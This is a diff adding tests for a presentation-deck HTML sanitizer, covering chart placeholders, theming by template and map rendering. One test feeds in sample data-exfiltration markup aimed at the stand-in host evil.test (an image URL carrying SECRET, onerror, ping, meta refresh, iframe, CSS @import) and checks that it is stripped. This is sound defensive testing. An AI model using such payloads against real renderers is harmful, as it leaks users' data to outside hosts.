@@ -18,6 +18,13 @@ import JSZip from 'jszip'
 import { sanitizeHtmlDeck, sanitizeDeckOutline, extractDeckOutline, clientWorkingSlides, parseInlineImages, spliceAttachedImages } from '../server/blocks.ts'
 import { renderPptxFromOps } from '../server/decks.ts'
 import { resolveDeckAssets } from '../client/src/lib/deckAssets.ts'
+import { resolveDeckCharts, findChartFigures, stripResolvedDeckCharts, encodeChartAttr } from '../shared/deckChartPlaceholders.ts'
+import { renderChartSvg } from '../shared/chart/svg.ts'
+import { createDeckMaps } from '../client/src/lib/deckMaps.ts'
+import { isMapType } from '../shared/chart/support.ts'
+import fs from 'node:fs'
+import { chartThemeFromTemplate } from '../shared/chart/theme.ts'
+import { DEFAULT_CHART_STRINGS } from '../shared/chart/describe.ts'
 import { zoneFromRatio, canDrop } from '../client/src/lib/treeDnd.ts'
 import { alignBoxes, distributeBoxes, computeSnap } from '../client/src/lib/deckAlign.ts'
 
@@ -54,6 +61,27 @@ const assert = (cond, msg) => {
   })
   assert(out && !/‹?script/i.test(out.slides[0]) && !out.slides[0].includes('<script'), 'sanitizeHtmlDeck strips <script>')
   assert(out && out.slides[0].includes('<p>oi</p>'), 'sanitizeHtmlDeck keeps the non-script markup')
+}
+
+// md-exfil T5: no-click egress paths are stripped, layout/SVG/data:/asset ids are kept
+{
+  const out = sanitizeHtmlDeck({
+    title: 'x',
+    slides: [
+      '<section style="padding:40px;background:#fff"><img src="https://evil.test/p.png?d=SECRET" onerror="x()"><img data-ds-asset-id=\'logo_1\'>' +
+        '<div style="background:url(https://evil.test/b.png);width:200px">a</div><a href="javascript:1" ping="https://evil.test/p">l</a>' +
+        '<meta http-equiv="refresh" content="0;url=https://evil.test/"><iframe src="https://evil.test/"></iframe>' +
+        '<svg viewBox="0 0 4 4"><image href="data:image/png;base64,AAAA"/><rect fill="url(#g)"/></svg><style>@import url(https://evil.test/c.css);h1{color:red}</style></section>',
+    ],
+  })
+  const h = out?.slides[0] || ''
+  assert(out && !/evil\.test|SECRET|onerror|javascript:|ping=|<meta|<iframe/i.test(h), 'sanitizeHtmlDeck strips handlers, script URLs, meta, frames, ping and remote references')
+  assert(/padding:40px;background:#fff/.test(h) && /width:200px/.test(h) && /h1\{color:red\}/.test(h), 'sanitizeHtmlDeck keeps inline styles and <style> rules')
+  assert(/<image href="data:image\/png/.test(h) && /fill="url\(#g\)"/.test(h), 'sanitizeHtmlDeck keeps SVG <image href=data:> and fragment paints')
+  assert(/data-ds-asset-id="logo_1"/.test(h), 'sanitizeHtmlDeck keeps a single-quoted data-ds-asset-id (as a double-quoted attribute)')
+  const again = sanitizeHtmlDeck({ title: 'x', slides: [h] })
+  assert(again && again.slides[0] === h, 'sanitizeHtmlDeck is idempotent')
+  assert(resolveDeckAssets("<img data-ds-asset-id='logo_1'>", new Map([['logo_1', 'data:image/png;base64,ZZ']])).includes('base64,ZZ'), 'resolveDeckAssets resolves a single-quoted id')
 }
 
 // empty / malformed inputs are rejected (return null, never throw)
@@ -402,6 +430,62 @@ const assert = (cond, msg) => {
   // center anchor can snap too: box center at left+20; put a guide there
   const centerSnap = computeSnap({ left: 0, top: 0, width: 40, height: 20 }, [22], [], 6)
   assert(centerSnap.dx === 2 && centerSnap.guideX === 22, 'computeSnap can snap the box center, not just edges')
+}
+
+// ---- 1d. chart placeholders (design-charts CH5) ------------------------------
+// The model writes <figure data-prism-chart='{spec v2}'>; the stored slide keeps ONLY that attribute, the renderer draws it with the TEMPLATE's theme (two
+// unrelated design systems here: nothing is tuned to either), a spec that cannot be drawn is a table, and a hand-drawn SVG slide is untouched.
+{
+  const chart = (type, extra = {}) => ({ v: 2, type, data: { series: [{ name: 'Receita', data: [{ label: 'Norte', value: 10 }, { label: 'Sul', value: 30 }, { label: 'Leste', value: 20 }] }] }, ...extra })
+  const fig = (spec, size = 'half') => `<figure class="prism-chart" data-size="${size}" data-prism-chart='${encodeChartAttr(spec)}'></figure>`
+  const slide = (...figs) => `<section class="slide"><h2>Resultados</h2>${figs.join('')}</section>`
+  const DS_A = { primaryColor: '#0b6e4f', secondaryColor: '#f0a202', accentColor: '#d1495b', backgroundColor: '#fdfaf3', bodyFont: 'Alpha Sans', palette: [{ varName: '--chart-1', value: '#0b6e4f' }] }
+  const DS_B = { primaryColor: '#7b2cbf', secondaryColor: '#00b4d8', accentColor: '#ff6b35', backgroundColor: '#10121a', bodyFont: 'Beta Serif', palette: [{ varName: '--series-1', value: '#7b2cbf' }] }
+  const opts = { render: renderChartSvg, strings: DEFAULT_CHART_STRINGS, locale: 'pt' }
+
+  const saved = sanitizeHtmlDeck({ title: 'D', slides: [slide(fig(chart('bar', { format: { title: 'Sul lidera' } })), fig(chart('line'), 'half'))] })
+  const stored = saved?.slides[0] || ''
+  assert(findChartFigures(stored).length === 2 && !/<svg/.test(stored), 'sanitizeHtmlDeck keeps two chart figures as the attribute only (no drawing stored)')
+  assert(sanitizeHtmlDeck({ title: 'D', slides: [stored] })?.slides[0] === stored, 'the canonical chart attribute is a fixed point of sanitizeHtmlDeck')
+
+  const a = resolveDeckCharts(stored, chartThemeFromTemplate(DS_A), opts)
+  const b = resolveDeckCharts(stored, chartThemeFromTemplate(DS_B), opts)
+  assert((a.match(/data-prism-chart-svg/g) || []).length === 2 && (b.match(/data-prism-chart-svg/g) || []).length === 2, 'both figures are drawn for each design system')
+  assert(a.toLowerCase().includes('#0b6e4f') && !a.toLowerCase().includes('#7b2cbf') && b.toLowerCase().includes('#7b2cbf') && !b.toLowerCase().includes('#0b6e4f'), 'the colours come from each template (control DS differs from the reference)')
+  assert(!a.includes('var(') && !b.includes('var('), 'the drawn charts carry no var() (an SVG var() paints black)')
+  assert(stripResolvedDeckCharts(a) === stored, 'stripping the drawing returns the stored slide')
+
+  const fatal = sanitizeHtmlDeck({ title: 'D', slides: [slide(fig({ ...chart('bar'), type: 'not-a-type' }))] })?.slides[0] || ''
+  assert(/<table/.test(fatal) && findChartFigures(fatal).length === 0, 'a spec that cannot be drawn is stored as a table')
+
+  const legacy = '<section class="slide"><svg viewBox="0 0 10 10"><rect width="5" height="5" fill="#123456"/></svg></section>'
+  assert(resolveDeckCharts(legacy, chartThemeFromTemplate(DS_A), opts) === legacy, 'a hand-drawn SVG slide is returned unchanged')
+}
+
+// ---- 1e. maps in a deck (charts C6, D41) ---------------------------------------
+// A map is the same placeholder: stored as the attribute only, drawn after its geometry has preloaded (a placeholder until then), a table when the labels do not
+// resolve. The .pptx gets it as an image like every chart (the export waits for the same preload): no geometry is ever stored in the slide.
+{
+  const DATA = new URL('../shared/geo/data/', import.meta.url)
+  const fetchJson = async (name) => JSON.parse(fs.readFileSync(new URL(name, DATA), 'utf8'))
+  const fig = (spec, size = 'full') => `<figure class="prism-chart" data-size="${size}" data-prism-chart='${encodeChartAttr(spec)}'></figure>`
+  const slide = (...figs) => `<section class="slide"><h2>Mapa</h2>${figs.join('')}</section>`
+  const uf = { v: 2, type: 'choropleth', data: { geo: [['SP', 120], ['RJ', 80], ['MG', 100], ['BA', 60], ['PR', 70], ['RS', 65], ['DF', 30], ['GO', 45]] }, format: { title: 'Receita por UF' } }
+  const pts = { v: 2, type: 'pointmap', data: { geo: [[-23.55, -46.63, 100, 'São Paulo'], [-22.9, -43.2, 80, 'Rio']] }, format: { title: 'Lojas' } }
+  const lost = { v: 2, type: 'choropleth', data: { geo: [['Foo', 1], ['Bar', 2]] }, format: { title: 'x' } }
+  const stored = sanitizeHtmlDeck({ title: 'D', slides: [slide(fig(uf, 'half'), fig(pts, 'half'))] })?.slides[0] || ''
+  assert(findChartFigures(stored).length === 2 && !/<svg|<path/.test(stored) && !stored.includes('data-prism-map'), 'maps are stored as the attribute only: no drawing, no geometry, never data-prism-map')
+  const maps = createDeckMaps(fetchJson)
+  const opts = { render: (s, c) => (isMapType(s.type) ? maps.render(s, c) : renderChartSvg(s, c)), pending: (s) => isMapType(s.type) && maps.pending(s), strings: DEFAULT_CHART_STRINGS, locale: 'pt' }
+  const theme = chartThemeFromTemplate({ primaryColor: '#0b6e4f', accentColor: '#d1495b', backgroundColor: '#fdfaf3' })
+  assert(resolveDeckCharts(stored, theme, opts) === stored, 'before the geometry preload a map is its stored placeholder (no table, no empty drawing)')
+  await maps.preload([stored])
+  const drawn = resolveDeckCharts(stored, theme, opts)
+  assert((drawn.match(/data-prism-chart-svg/g) || []).length === 2 && !drawn.includes('var('), 'after the preload both maps are drawn with resolved colours')
+  assert(stripResolvedDeckCharts(drawn) === stored, 'stripping the drawing returns the stored map slide')
+  const lostStored = slide(fig(lost))
+  await maps.preload([lostStored])
+  assert(/<table/.test(resolveDeckCharts(lostStored, theme, opts)), 'a map whose labels do not resolve is a table')
 }
 
 if (failures) {
